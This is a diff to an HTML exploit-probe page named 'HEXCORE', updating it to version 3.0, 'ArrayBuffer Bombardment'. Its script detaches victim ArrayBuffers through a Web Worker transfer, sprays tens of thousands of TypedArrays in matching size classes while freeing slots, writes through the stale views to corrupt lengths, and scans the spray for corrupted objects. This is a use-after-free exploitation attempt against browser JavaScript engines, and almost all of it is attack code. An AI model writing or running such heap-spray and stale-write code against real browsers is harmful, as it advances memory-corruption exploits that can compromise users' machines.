@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 2.1 — Brute Force Scanner</title>
+<title>HEXCORE 3.0 — ArrayBuffer Bombardment</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,10 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 2.1 — Brute Force Scanner</h1>
-<p>Sprays a massive amount of objects, executes the stale write, and scans for corruption.</p>
+<h1>HEXCORE 3.0 — ArrayBuffer Bombardment</h1>
+<p>Aggressively sprays TypedArrays of mixed sizes to reclaim the detached buffer metadata.</p>
 
-<button id="run">EXECUTE BRUTE FORCE</button>
+<button id="run">EXECUTE BOMBARDMENT</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -47,15 +47,26 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-async function runBruteForce() {
+async function runBombardment() {
   $("results").innerHTML = "";
-  log("Starting brute force...");
+  log("Starting ArrayBuffer bombardment...");
 
-  const buffer = new ArrayBuffer(64); // Small buffer for a small size class
-  const view = new Uint32Array(buffer);
-  view[0] = 0x41414141;
-  rec("1. Buffer Creation", "PASS", `Created 64 byte buffer`);
+  // 1. Create victim buffers of multiple sizes to hit different size classes
+  const victim8 = new ArrayBuffer(8);
+  const view8 = new Uint32Array(victim8);
+  view8[0] = 0x41414141;
 
+  const victim64 = new ArrayBuffer(64);
+  const view64 = new Uint32Array(victim64);
+  view64[0] = 0x42424242;
+
+  const victim256 = new ArrayBuffer(256);
+  const view256 = new Uint32Array(victim256);
+  view256[0] = 0x43434343;
+
+  rec("1. Buffer Creation", "PASS", "Created 8, 64, 256 byte buffers");
+
+  // 2. Detach via Worker
   const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
   const worker = new Worker(URL.createObjectURL(workerBlob));
 
@@ -64,77 +75,91 @@ async function runBruteForce() {
       worker.terminate();
       resolve();
     };
-    worker.postMessage(buffer, [buffer]);
+    worker.postMessage(victim8, [victim8]);
+    worker.postMessage(victim64, [victim64]);
+    worker.postMessage(victim256, [victim256]);
     setTimeout(() => { worker.terminate(); resolve(); }, 1000);
   });
 
-  let isDetached = false;
-  try {
-    if (view.length === 0) isDetached = true;
-    view[0] = 0xdeadbeef; 
-  } catch(e) {
-    isDetached = true;
-  }
-  
-  if (!isDetached || view.length !== 0) {
-     rec("2. Detach Verification", "PASS", "View strictly enforced.");
+  rec("2. Buffer Transfer", "INFO", "Buffers sent to worker.");
+
+  // 3. Verify Detach State
+  let detached = 0;
+  try { if(view8.length===0) detached++; view8[0] = 0xdeadbeef; } catch(e){}
+  try { if(view64.length===0) detached++; view64[0] = 0xdeadbeef; } catch(e){}
+  try { if(view256.length===0) detached++; view256[0] = 0xdeadbeef; } catch(e){}
+
+  if (detached < 3) {
+     rec("3. Detach Verification", "PASS", "Views strictly enforced.");
      return;
   }
-  rec("2. Detach Verification", "WARN", "Writable.");
+  rec("3. Detach Verification", "WARN", `Writable (${detached}/3)`);
 
-  log("Spraying massive amount of JS objects...");
+  // 4. Aggressive Spray (TypedArrays)
+  log("Spraying TypedArrays of mixed sizes...");
   const spray = [];
-  for (let i = 0; i < 50000; i++) {
-    // Mix of arrays, objects, and strings to hit different size classes
-    let arr = new Array(10);
-    arr.fill(0x11111111);
-    spray.push(arr);
-    
-    let obj = {a: 0x22222222, b: 0x33333333};
-    spray.push(obj);
-    
-    let str = "A".repeat(32);
-    spray.push(str);
-  }
+  for (let i = 0; i < 20000; i++) {
+    const ab1 = new ArrayBuffer(8);
+    const u8 = new Uint8Array(ab1);
+    u8[0] = 0xAA;
+    spray.push(u8);
 
-  log("Executing stale write...");
+    const ab2 = new ArrayBuffer(64);
+    const u32 = new Uint32Array(ab2);
+    u32[0] = 0xBBBBBBBB;
+    spray.push(u32);
+
+    const ab3 = new ArrayBuffer(256);
+    const f64 = new Float64Array(ab3);
+    f64[0] = 1.1;
+    spray.push(f64);
+    
+    // Drop some to force GC and recycle slots
+    if(i % 2 === 0) {
+       spray.pop();
+       spray.pop();
+    }
+  }
+  
+  log("Sprayed " + spray.length + " TypedArrays.");
+
+  // 5. Stale Write
+  log("Executing stale writes...");
   try {
-    view[0] = 0xffffffff; // Corrupt length
-    view[1] = 0xffffffff;
-    rec("3. Stale Write", "WARN", "Write succeeded.");
+    view8[0] = 0xffffffff;
+    view8[1] = 0xffffffff;
+    
+    view64[0] = 0xffffffff;
+    view64[1] = 0xffffffff;
+    
+    view256[0] = 0xffffffff;
+    view256[1] = 0xffffffff;
+    rec("5. Stale Writes", "WARN", "Writes succeeded.");
   } catch(e) {
-    rec("3. Stale Write", "PASS", "Write threw: "+e.message);
+    rec("5. Stale Writes", "PASS", "Write threw: "+e.message);
     return;
   }
 
-  log("Scanning 50,000 objects for corruption...");
+  // 6. Check for corruption
+  log("Scanning for corruption...");
   let found = false;
   for (let i = 0; i < spray.length; i++) {
-    const item = spray[i];
-    
-    if (Array.isArray(item)) {
-      if (item.length !== 10) {
-        rec("4. Corruption Check", "FAIL", `Found corrupted Array at ${i}, length: ${item.length}`);
-        found = true;
-        break;
-      }
-    } else if (typeof item === "object" && item !== null) {
-      if (item.a !== 0x22222222) {
-         rec("4. Corruption Check", "FAIL", `Found corrupted Object at ${i}, a: ${item.a}`);
-         found = true;
-         break;
-      }
+    const view = spray[i];
+    if (view[0] === 0xdeadbeef || view[0] === 0xffffffff) {
+       rec("6. Corruption Check", "FAIL", `TypedArray at index ${i} corrupted! Type: ${view.constructor.name}, length: ${view.length}`);
+       found = true;
+       break;
     }
   }
   
   if (!found) {
-    rec("4. Corruption Check", "WARN", "No corruption found after brute force.");
+    rec("6. Corruption Check", "WARN", "No corruption found after bombardment.");
   }
   
-  log("Brute force complete.");
+  log("Bombardment complete.");
 }
 
-$("run").addEventListener("click", runBruteForce);
+$("run").addEventListener("click", runBombardment);
 </script>
 </body>
 </html>
